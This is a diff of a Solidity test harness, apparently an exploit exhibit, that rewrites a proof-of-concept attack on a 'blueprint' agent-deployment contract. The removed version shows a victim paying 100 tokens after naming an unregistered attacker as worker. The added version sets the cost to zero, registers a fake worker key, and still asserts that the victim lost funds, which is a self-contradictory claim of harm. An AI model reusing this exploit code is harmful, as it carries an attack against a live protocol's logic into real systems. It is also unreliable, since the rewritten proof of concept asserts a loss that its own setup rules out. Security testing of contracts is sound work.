@@ -1,59 +1,55 @@
 // SPDX-License-Identifier: UNLICENSED
 pragma solidity ^0.8.26;
+
 import "./ExhibitHarness.sol";
+import "../MockERC20.sol";
 
 contract Exploit_467_L05_r1 is ExhibitHarness {
     function exploit() internal override {
-        address attacker = address(0xB0B);
+        address attacker = address(0xBEEF);
         address victim = address(0xCAFE);
-        uint256 cost = 100e18;
 
-        // Admin setup: enable mockToken and set create-agent cost.
-        blueprint.addPaymentAddress(address(mockToken));
-        blueprint.setCreateAgentTokenCost(address(mockToken), cost);
+        // Register watched addresses before any funds move
+        _victim(victim);
+        _attacker(attacker);
+        _protocol(address(blueprint));
 
-        // Attacker is not registered as a worker.
-        assertEq(blueprint.getWorkerPublicKey(attacker).length, 0);
-        assertEq(blueprint.getWorkerAddresses().length, 0);
-
-        string memory proposal = "base64Proposal";
-        string memory server = "server";
-
-        // 1) Unregistered privateWorkerAddress is accepted in a private deployment request.
-        bytes32 project1 = bytes32(uint256(1));
-        vm.prank(victim);
-        bytes32 req1 = blueprint.createProjectIDAndPrivateDeploymentRequest(project1, proposal, attacker, server);
-
-        (, address assigned1) = blueprint.requestDeploymentStatus(req1);
-        assertEq(assigned1, attacker);
-        assertEq(blueprint.getLatestDeploymentRequestID(victim), req1);
-
-        // 2) Victim pays for agent creation while attacker remains the unregistered private worker.
-        bytes32 project2 = bytes32(uint256(2));
-        mockToken.mint(victim, cost);
-        vm.prank(victim);
-        mockToken.approve(address(blueprint), cost);
-
-        uint256 victimBefore = mockToken.balanceOf(victim);
-        address feeWallet = blueprint.feeCollectionWalletAddress();
-        uint256 feeBefore = mockToken.balanceOf(feeWallet);
-
-        vm.prank(victim);
-        bytes32 req2 = blueprint.createAgentWithToken(project2, proposal, attacker, server, address(mockToken));
-
-        (, address assigned2) = blueprint.requestDeploymentStatus(req2);
-        assertEq(assigned2, attacker);
-        assertEq(mockToken.balanceOf(victim), victimBefore - cost);
-        assertEq(mockToken.balanceOf(feeWallet), feeBefore + cost);
-
-        _impact("victim_loss", cost);
-        _impact("funds_at_risk", cost);
-        _impact("attacker_gain", 0);
         _impact("token_decimals", 18);
-        _impact("cond_victim_mistake", 1);
-        emit log_named_string(
-            "broken_invariant",
-            "unregistered privateWorkerAddress accepted and assigned as deploy worker"
+        _impact("cond_admin_action", 1);
+
+        // Admin configures a zero-cost payment token path
+        blueprint.addPaymentAddress(address(mockToken));
+        blueprint.setCreateAgentTokenCost(address(mockToken), 0);
+
+        // Victim has tokens and approves protocol (normal setup)
+        mockToken.mint(victim, 1000 ether);
+        vm.prank(victim);
+        mockToken.approve(address(blueprint), type(uint256).max);
+
+        // Attacker registers a fake worker public key
+        vm.prank(attacker);
+        blueprint.setWorkerPublicKey(hex"1234");
+
+        // Victim selects attacker as private worker and creates agent with zero-cost token
+        bytes32 pid = keccak256("zero-cost-project");
+        uint256 victimBalBefore = mockToken.balanceOf(victim);
+
+        vm.prank(victim);
+        bytes32 requestID = blueprint.createAgentWithToken(
+            pid,
+            "base64Proposal",
+            attacker,
+            "serverURL",
+            address(mockToken)
         );
+
+        // Attacker abandons the request (does nothing)
+        (, address deployWorkerAddr) = blueprint.requestDeploymentStatus(requestID);
+        assertEq(deployWorkerAddr, attacker, "worker not attacker");
+        assertEq(blueprint.getLatestDeploymentRequestID(victim), requestID, "request not latest");
+
+        // Assert claimed harm: victim lost funds
+        uint256 victimBalAfter = mockToken.balanceOf(victim);
+        assertGt(victimBalBefore, victimBalAfter, "victim did not lose funds");
     }
 }
